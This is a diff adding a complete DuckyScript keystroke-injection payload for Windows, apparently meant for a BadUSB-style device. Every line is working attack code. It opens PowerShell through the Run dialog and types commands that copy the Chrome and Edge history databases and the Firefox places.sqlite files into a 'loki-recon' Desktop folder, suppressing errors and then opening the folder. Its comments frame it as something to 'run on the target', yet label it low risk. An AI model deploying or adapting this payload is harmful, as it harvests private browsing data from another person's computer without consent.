@@ -1,0 +1,16 @@
+REM TITLE: Copies Chrome, Edge and Firefox history databases to Desktop\loki-recon and opens the folder
+REM OS: Windows 10/11
+REM RISK: low - read only
+REM REQUIRES: PowerShell
+REM USAGE: arm + run on the target
+DELAY 700
+GUI r
+DELAY 800
+STRING powershell -NoP
+ENTER
+DELAY 1800
+STRINGLN New-Item -ItemType Directory -Force "$env:USERPROFILE\Desktop\loki-recon" | Out-Null
+STRINGLN Copy-Item "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\History" "$env:USERPROFILE\Desktop\loki-recon\chrome-history.db" -Force -ErrorAction SilentlyContinue
+STRINGLN Copy-Item "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\History" "$env:USERPROFILE\Desktop\loki-recon\edge-history.db" -Force -ErrorAction SilentlyContinue
+STRINGLN Copy-Item "$env:APPDATA\Mozilla\Firefox\Profiles\*\places.sqlite" "$env:USERPROFILE\Desktop\loki-recon" -Force -ErrorAction SilentlyContinue
+STRINGLN explorer "$env:USERPROFILE\Desktop\loki-recon"
